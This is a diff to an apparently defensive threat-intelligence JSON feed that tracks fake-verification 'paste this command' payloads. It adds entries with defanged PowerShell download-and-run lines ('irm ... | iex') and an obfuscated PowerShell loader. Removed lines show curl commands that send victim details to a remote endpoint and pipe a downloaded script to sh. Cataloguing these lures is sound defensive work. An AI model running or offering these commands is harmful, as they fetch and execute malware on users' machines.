@@ -119,6 +119,35 @@
     ]
   },
   {
+    "Pattern": "irm '<URL>' | iex;",
+    "DistinctPayloadCount": 9,
+    "ReportCount": 9,
+    "FirstSeen": "2026-12-17T23:32:11.936000+00:00",
+    "LastSeen": "2026-12-18T05:49:37.447000+00:00",
+    "ReportIds": [
+      "cmxs7211x05lx0omle1hssyjv",
+      "cmxs8h1oh05my0omlwqnr0l6f",
+      "cmxs8he5x05nt0oml2lhm2bg4",
+      "cmxsa9wxt05pw0omlcydqc5mb",
+      "cmxsfrown05tt0oml0xguqyqu",
+      "cmxsj8tdy079d0oml9uxwrd4v",
+      "cmxsk3x1e07fn0omld3pm8zyo",
+      "cmxsk41fn07h20omlcqyblnmk",
+      "cmxskjegl07jk0omlycxyyreb"
+    ],
+    "PayloadExamples": [
+      "irm 'https://prediyama[.]icu/0256dc8ulcZ5zcB1=1cd2b511cc02581a' | iex;",
+      "irm 'https://prediyama[.]icu/1IWlctvC0pjhdtrV=4bced8fd561bc8e5' | iex;",
+      "irm 'https://prediyama[.]icu/G2K3YjzOGPZDH97x=0aa4eb7f39684b5a' | iex;",
+      "irm 'https://prediyama[.]icu/NFarbQ2FV_j24-w4=8a5617c4098dc63d' | iex;",
+      "irm 'https://prediyama[.]icu/OYCjRbqaVrSmhAXf=0e4ce1098c23d7bf' | iex;",
+      "irm 'https://prediyama[.]icu/SxUdYBPYrvIj81hQ=a9f5b913ea47b7d2' | iex;",
+      "irm 'https://prediyama[.]icu/buEQw25Ig7Blksvw=0e70485b1828d5aa' | iex;",
+      "irm 'https://prediyama[.]icu/o-r3Ob5c-is157_u=49e7b675a16ea811' | iex;",
+      "irm 'https://prediyama[.]icu/ofnTgyTO7dVRQL4i=72d216872c5d15a0' | iex;"
+    ]
+  },
+  {
     "Pattern": "IRM <URL> | IEX",
     "DistinctPayloadCount": 8,
     "ReportCount": 100,
@@ -262,29 +291,6 @@
       "curl -sL -d \"id=7d287e58-ee06-46f2-8782-d7af9a575b6b&location=Europe%2FAmsterdam%20%7C%20en-US&siteUrl=https%3A%2F%2Fmidfloridapetroleum[.]com%2F&os=Linux%20x86_64&lastVisitAt=2026-12-15T00%3A42%3A37.049Z&lastShellAt=2026-12-15T00%3A42%3A37.049Z\" \"https://script[.]google[.]com/macros/s/AKfycbwR4W_Fm4dL82LZC49P_G58-W06_Z_TMez_MEHLaklDe_nTe5wlqlWBsD02XGR-KYIX3A/exec\" && curl -fsSL \"https://softify[.]lat/u/8ecec3ba\" | sh",
       "curl -sL -d \"id=823e49b5-8fcb-445b-911d-180710084c1b&location=Europe%2FAmsterdam%20%7C%20en-US&siteUrl=https%3A%2F%2Fprothomjanata[.]com%2F&os=Linux%20x86_64&lastVisitAt=2026-12-11T06%3A44%3A08.425Z&lastShellAt=2026-12-11T06%3A44%3A08.425Z\" \"https://script[.]google[.]com/macros/s/AKfycbwR4W_Fm4dL82LZC49P_G58-W06_Z_TMez_MEHLaklDe_nTe5wlqlWBsD02XGR-KYIX3A/exec\" && curl -fsSL \"https://softify[.]lat/u/8ecec3ba\" | sh",
       "curl -sL -d \"id=87ad8a8b-73db-40b2-8d8c-44cd097b5d10&location=Europe%2FAmsterdam%20%7C%20en-US&siteUrl=https%3A%2F%2Fmkrconsultant[.]com%2F&os=Linux%20x86_64&lastVisitAt=2026-12-11T06%3A46%3A01.815Z&lastShellAt=2026-12-11T06%3A46%3A01.815Z\" \"https://script[.]google[.]com/macros/s/AKfycbwR4W_Fm4dL82LZC49P_G58-W06_Z_TMez_MEHLaklDe_nTe5wlqlWBsD02XGR-KYIX3A/exec\" && curl -fsSL \"https://softify[.]lat/u/8ecec3ba\" | sh"
-    ]
-  },
-  {
-    "Pattern": "irm '<URL>' | iex;",
-    "DistinctPayloadCount": 6,
-    "ReportCount": 6,
-    "FirstSeen": "2026-12-17T23:32:11.936000+00:00",
-    "LastSeen": "2026-12-18T05:13:23.956000+00:00",
-    "ReportIds": [
-      "cmxs7211x05lx0omle1hssyjv",
-      "cmxs8h1oh05my0omlwqnr0l6f",
-      "cmxs8he5x05nt0oml2lhm2bg4",
-      "cmxsa9wxt05pw0omlcydqc5mb",
-      "cmxsfrown05tt0oml0xguqyqu",
-      "cmxsj8tdy079d0oml9uxwrd4v"
-    ],
-    "PayloadExamples": [
-      "irm 'https://prediyama[.]icu/0256dc8ulcZ5zcB1=1cd2b511cc02581a' | iex;",
-      "irm 'https://prediyama[.]icu/NFarbQ2FV_j24-w4=8a5617c4098dc63d' | iex;",
-      "irm 'https://prediyama[.]icu/SxUdYBPYrvIj81hQ=a9f5b913ea47b7d2' | iex;",
-      "irm 'https://prediyama[.]icu/buEQw25Ig7Blksvw=0e70485b1828d5aa' | iex;",
-      "irm 'https://prediyama[.]icu/o-r3Ob5c-is157_u=49e7b675a16ea811' | iex;",
-      "irm 'https://prediyama[.]icu/ofnTgyTO7dVRQL4i=72d216872c5d15a0' | iex;"
     ]
   },
   {
@@ -1020,6 +1026,19 @@
     ],
     "PayloadExamples": [
       "powershell \"Write-Host(&{iex(irm(('elxx'+'vvx')+('.x'+'yz/i')))})2>$null\" # Security check ✔️ I'm not a robot Verification ID: 317932"
+    ]
+  },
+  {
+    "Pattern": "powershell \"function eeu { param($t) & (\\\"{1}{0}\\\" -f 'ex','i') $t } $d = eeu(\\\"$(-join 'ovni'[-1..-4])ke-we$(-join 'uqerb'[-1..-5])est -ur$(-join '/:sptth i'[-1..-9])/dkfirfk.com/83G6` `-useb$(-join 'srapcisa'[-1..-8])ing\\\"); eeu $d.Content\"",
+    "DistinctPayloadCount": 1,
+    "ReportCount": 1,
+    "FirstSeen": "2026-12-18T05:26:42.163000+00:00",
+    "LastSeen": "2026-12-18T05:26:42.163000+00:00",
+    "ReportIds": [
+      "cmxsjpx9b07e60omlne0men87"
+    ],
+    "PayloadExamples": [
+      "powershell \"function eeu { param($t) & (\\\"{1}{0}\\\" -f 'ex','i') $t } $d = eeu(\\\"$(-join 'ovni'[-1..-4])ke-we$(-join 'uqerb'[-1..-5])est -ur$(-join '/:sptth i'[-1..-9])/dkfirfk[.]com/83G6` `-useb$(-join 'srapcisa'[-1..-8])ing\\\"); eeu $d.Content\""
     ]
   },
   {
